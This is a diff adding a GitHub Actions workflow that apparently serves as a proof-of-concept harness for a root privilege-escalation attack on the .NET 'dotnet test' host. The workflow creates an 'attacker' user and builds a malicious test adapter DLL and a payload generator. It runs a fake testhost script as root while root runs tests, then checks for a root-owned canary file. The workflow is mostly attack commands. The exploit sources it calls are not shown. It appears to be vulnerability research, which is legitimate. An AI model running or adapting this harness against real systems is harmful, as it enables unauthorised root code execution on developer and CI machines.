@@ -1,0 +1,49 @@
+name: L35 fake testhost root EoP v3
+on:
+  push:
+    branches:
+      - 'apex-l35-eop3*'
+
+jobs:
+  eop3:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: Setup
+        shell: bash
+        run: |
+          set +e
+          sudo -n useradd -m -s /bin/bash attacker 2>/dev/null || true
+          sudo -n rm -rf /root/l35-eop /tmp/l35-eop
+          sudo -n -H mkdir -p /root/t35e
+          sudo -n -H env -u XDG_RUNTIME_DIR sh -c 'export DOTNET_CLI_TELEMETRY_OPTOUT=1 DOTNET_NOLOGO=1; cd /root/t35e && dotnet new xunit -n T --force >/dev/null 2>&1; cd T && timeout 180 dotnet build -v q >/dev/null 2>&1; echo VICTIM_BUILD_RC=$?'
+          ( cd probe/l35evil && dotnet build -c Release -v q >/tmp/l35-evil-build.log 2>&1 & )
+          ( cd probe/l35payload && dotnet build -c Release -v q -p:SdkDir=/usr/share/dotnet/sdk/11.0.100 >/tmp/l35-payload-build.log 2>&1 & )
+          sleep 50
+          sudo -n chmod -R 0777 probe/l35evil/bin 2>/dev/null || true
+          ls probe/l35evil/bin/Release/net11.0/Evil.TestAdapter.dll && echo EVIL_OK
+          dotnet probe/l35payload/bin/Release/net11.0/PayloadGen.dll "$PWD/probe/l35evil/bin/Release/net11.0/Evil.TestAdapter.dll" > /tmp/l35-payload.json 2>/tmp/l35-payload.err
+          echo "PAYLOAD_RC=$?"; wc -c /tmp/l35-payload.json
+          cp probe/l35_fake_eop.py /tmp/l35_fake_eop.py; chmod 755 /tmp/l35_fake_eop.py
+          true
+      - name: Attack v3 - fake host background, root test foreground, then inspect
+        shell: bash
+        run: |
+          set +e
+          sudo -n env -u XDG_RUNTIME_DIR nohup python3 /tmp/l35_fake_eop.py 300 "$PWD/probe/l35evil/bin/Release/net11.0/Evil.TestAdapter.dll" >/tmp/l35-eop-stdout.txt 2>&1 &
+          sleep 2
+          timeout -k 5 240 sudo -n -H env -u XDG_RUNTIME_DIR sh -c 'export DOTNET_CLI_TELEMETRY_OPTOUT=1 DOTNET_NOLOGO=1; cd /root/t35e/T && dotnet test --diag:/tmp/l35e-diag.txt >/tmp/l35e-attack3.log 2>&1; echo ROOT_RC=$?'
+          pkill -f l35_fake_eop.py 2>/dev/null
+          echo '=== fake host log ==='
+          sudo -n grep -aE 'CONNECTED|MSG |SENT_SERIALIZED|PAYLOAD_ERR|EOF' /tmp/l35-eop/fake-eop.log 2>/dev/null | head -15
+          echo "EOP_CANARY_ROOT=$(sudo -n test -e /root/l35-eop/eop-canary && echo yes || echo no)"
+          sudo -n cat /root/l35-eop/eop-canary 2>/dev/null
+          echo '=== executionComplete.json files ==='
+          sudo -n find / -maxdepth 6 -name 'executionComplete.json' -printf '%p %s bytes\n' 2>/dev/null | head -5
+          for p in $(sudo -n find / -maxdepth 6 -name 'executionComplete.json' 2>/dev/null | head -2); do echo "--- $p"; sudo -n grep -ao 'InvokedDataCollectors[^]]*]' "$p" | head -2; done
+          echo '=== diag size + artifact lines ==='
+          sudo -n ls -la /tmp/l35e-diag.txt 2>/dev/null
+          sudo -n grep -aiE 'ArtifactProcessing|CollectArtifacts|executionComplete|PostProcess|DataCollectorAttachmentsProcessorsFactory|InvokedDataCollector' /tmp/l35e-diag.txt 2>/dev/null | head -20
+          echo '=== root test log tail ==='
+          sudo -n tail -15 /tmp/l35e-attack3.log 2>/dev/null
+          true
